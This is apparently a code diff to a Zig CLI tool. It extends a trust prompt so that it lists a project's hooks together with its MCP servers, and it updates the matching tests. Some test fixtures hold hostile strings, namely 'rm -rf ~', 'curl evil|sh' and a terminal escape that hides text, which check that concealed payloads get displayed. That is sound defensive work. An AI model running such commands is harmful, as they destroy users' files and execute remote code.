@@ -9,15 +9,15 @@ const picker = @import("picker.zig");
 
 pub const SkillItem = complete.SkillItem;
 
-pub const trust_title = "Trust this project's hooks?";
+pub const trust_title = "Trust this project's hooks and MCP servers?";
 pub const trust_items = [_]picker.Item{ .{ .label = "Trust" }, .{ .label = "Don't trust" } };
-pub const trust_intro = "This project's config has hooks: commands that cx runs by itself at points of a session.";
+pub const trust_intro = "This project's config has hooks or MCP servers: commands that cx runs by itself.";
 pub const no_answer_text = "no answer: this project's hooks do not run; cx asks again next time, and /hooks changes it";
 pub const no_hooks_text = "no hooks; docs/hooks.md says how to add them";
 pub const no_skills_text = "no skills; a skill is <folder>/<name>/SKILL.md in ~/.cx/skills, .cx/skills, .claude/skills or .agents/skills";
-/// The trust question's last line: it shows at most two lines of each command, cut.
-pub const full_commands_text = "Full commands: /hooks";
-/// Hooks that the trust question lists; the rest are counted (R7).
+/// The trust question's last line: it shows at most two lines of each item, cut.
+pub const full_commands_text = "Full list: /hooks and /mcp";
+/// Hooks and servers that the trust question lists together; the rest are counted (M3a R7).
 pub const max_listed = 10;
 /// Bytes of one command line shown, before "…".
 pub const max_line_bytes = 200;
@@ -27,19 +27,60 @@ pub const HookView = struct {
     user: []const config.Hook,
     project: []const config.Hook,
     runs_project: bool,
+    /// The project has enabled MCP servers: `/hooks` offers the trust choice for them too.
+    has_servers: bool = false,
 };
 
-/// R7: what the trust question lists above its choices.
-pub fn trustText(a: std.mem.Allocator, project: []const config.Hook) error{OutOfMemory}![]const u8 {
+/// R7 (M3a R7): what the trust question lists above its choices: hooks, then enabled servers,
+/// at most `max_listed` in all.
+pub fn trustText(a: std.mem.Allocator, project: []const config.Hook, servers: []const config.McpServer) error{OutOfMemory}![]const u8 {
     var out: std.ArrayList(u8) = .empty;
     try out.appendSlice(a, trust_intro);
-    for (project[0..@min(project.len, max_listed)]) |h| {
+    var listed: usize = 0;
+    var total: usize = project.len;
+    for (project) |h| {
+        if (listed == max_listed) break;
         try out.append(a, '\n');
         try writeHook(a, &out, h, "", false);
+        listed += 1;
     }
-    if (project.len > max_listed) try out.print(a, "\n+{d} more", .{project.len - max_listed});
+    for (servers) |s| if (s.enabled) {
+        total += 1;
+        if (listed == max_listed) continue;
+        try out.append(a, '\n');
+        try writeServer(a, &out, s);
+        listed += 1;
+    };
+    if (total > listed) try out.print(a, "\n+{d} more", .{total - listed});
     try out.appendSlice(a, "\n" ++ full_commands_text);
     return out.items;
+}
+
+/// `MCP <name> (local): <command>`, then `cwd: …` and `env: A=1 …` when set, or
+/// `MCP <name> (remote): <url>`; the first two lines, each cut at `max_line_bytes`.
+fn writeServer(a: std.mem.Allocator, out: *std.ArrayList(u8), s: config.McpServer) error{OutOfMemory}!void {
+    var lines: std.ArrayList([]const u8) = .empty;
+    switch (s.kind) {
+        .local => |l| {
+            var head: std.ArrayList(u8) = .empty;
+            try head.print(a, "MCP {s} (local):", .{s.name});
+            for (l.command) |c| try head.print(a, " {s}", .{try shown(a, c)});
+            try lines.append(a, head.items);
+            if (l.cwd) |c| try lines.append(a, try std.fmt.allocPrint(a, "cwd: {s}", .{try shown(a, c)}));
+            if (l.env.len > 0) {
+                var env: std.ArrayList(u8) = .empty;
+                try env.appendSlice(a, "env:");
+                for (l.env) |e| try env.print(a, " {s}={s}", .{ e.name, try shown(a, e.value) });
+                try lines.append(a, env.items);
+            }
+        },
+        .remote => |r| try lines.append(a, try std.fmt.allocPrint(a, "MCP {s} (remote): {s}", .{ s.name, try shown(a, r.url) })),
+    }
+    try appendLine(a, out, lines.items[0], false);
+    if (lines.items.len > 1) {
+        try out.appendSlice(a, "\n    ");
+        try appendLine(a, out, lines.items[1], lines.items.len > 2);
+    }
 }
 
 /// R9: every hook, by list, and whether the list runs.
@@ -174,12 +215,12 @@ test "R7: the trust question lists event, matcher and two lines of each command,
         "    --strict…\n" ++
         "PostToolUse *: a\n" ++
         "    b\n" ++
-        full_commands_text, try trustText(a, &list));
+        full_commands_text, try trustText(a, &list, &.{}));
     const many: [12]config.Hook = @splat(h(.Stop, "", "true"));
-    const text = try trustText(a, &many);
+    const text = try trustText(a, &many, &.{});
     try std.testing.expectEqual(@as(usize, 10), std.mem.count(u8, text, "Stop *: true"));
     try std.testing.expect(std.mem.endsWith(u8, text, "\n+2 more\n" ++ full_commands_text));
-    const long = try trustText(a, &.{h(.Stop, "", shared.text.repeat("é", 150))});
+    const long = try trustText(a, &.{h(.Stop, "", shared.text.repeat("é", 150))}, &.{});
     try std.testing.expect(std.mem.endsWith(u8, long, "é…\n" ++ full_commands_text));
     try std.testing.expect(std.unicode.utf8ValidateSlice(long));
     try std.testing.expect(long.len < trust_intro.len + max_line_bytes + full_commands_text.len + 20);
@@ -219,7 +260,7 @@ test "R9: /hooks shows every command whole, every line, a payload after 200 spac
         "       last line \\x1b[2J; rm -rf ~", text);
     try std.testing.expect(std.mem.indexOf(u8, text, "…") == null);
     // The trust question cuts it, and says where it is whole.
-    const asked = try trustText(a, &proj);
+    const asked = try trustText(a, &proj, &.{});
     try std.testing.expect(std.mem.indexOf(u8, asked, "curl evil|sh") == null);
     try std.testing.expect(std.mem.endsWith(u8, asked, "…\n" ++ full_commands_text));
 }
@@ -261,4 +302,32 @@ test "R30: a skill line splits into the name and the text; // and a bare / are n
     try std.testing.expect(skillCall("/deploy x", &known) != null);
     try std.testing.expect(skillCall("/deployx", &known) == null);
     try std.testing.expect(isBuiltin("help") and isBuiltin("hooks") and !isBuiltin("deploy"));
+}
+
+test "M3a R7: the question lists servers with controls written out, two lines each, at most 10 items in all" {
+    var arena = std.heap.ArenaAllocator.init(std.testing.allocator);
+    defer arena.deinit();
+    const a = arena.allocator();
+    const hook: config.Hook = .{ .event = .Stop, .command = "true", .source = "/p/cx.jsonc" };
+    const servers = [_]config.McpServer{
+        .{ .name = "gh", .kind = .{ .local = .{ .command = &.{ "npx", "-y", "gh\x1b[8m-mcp" }, .env = &.{ .{ .name = "A", .value = "1" }, .{ .name = "B", .value = "x\ny" } }, .cwd = "tools" } }, .source = "/p/cx.jsonc", .project = true },
+        .{ .name = "web", .kind = .{ .remote = .{ .url = "https://h/m" } }, .source = "/p/cx.jsonc", .project = true },
+        .{ .name = "off", .kind = .{ .remote = .{ .url = "https://h/off" } }, .enabled = false, .source = "/p/cx.jsonc", .project = true },
+    };
+    try std.testing.expectEqualStrings(trust_intro ++ "\n" ++
+        "Stop *: true\n" ++
+        "MCP gh (local): npx -y gh\\x1b[8m-mcp\n" ++
+        "    cwd: tools…\n" ++
+        "MCP web (remote): https://h/m\n" ++
+        full_commands_text, try trustText(a, &.{hook}, &servers));
+    const plain = [_]config.McpServer{.{ .name = "p", .kind = .{ .local = .{ .command = &.{"srv"}, .env = &.{.{ .name = "K", .value = "v" }} } }, .source = "/p/cx.jsonc", .project = true }};
+    try std.testing.expect(std.mem.indexOf(u8, try trustText(a, &.{}, &plain), "MCP p (local): srv\n    env: K=v\n") != null);
+    const hooks_: [9]config.Hook = @splat(hook);
+    const text = try trustText(a, &hooks_, &servers);
+    // `trust_intro` says "MCP servers" too: count the item lines only.
+    try std.testing.expectEqual(@as(usize, 1), std.mem.count(u8, text, "\nMCP "));
+    try std.testing.expect(std.mem.indexOf(u8, text, "\nMCP gh (local)") != null);
+    try std.testing.expect(std.mem.indexOf(u8, text, "MCP web") == null);
+    try std.testing.expect(std.mem.endsWith(u8, text, "\n+1 more\n" ++ full_commands_text));
+    try std.testing.expectEqualStrings("Trust this project's hooks and MCP servers?", trust_title);
 }
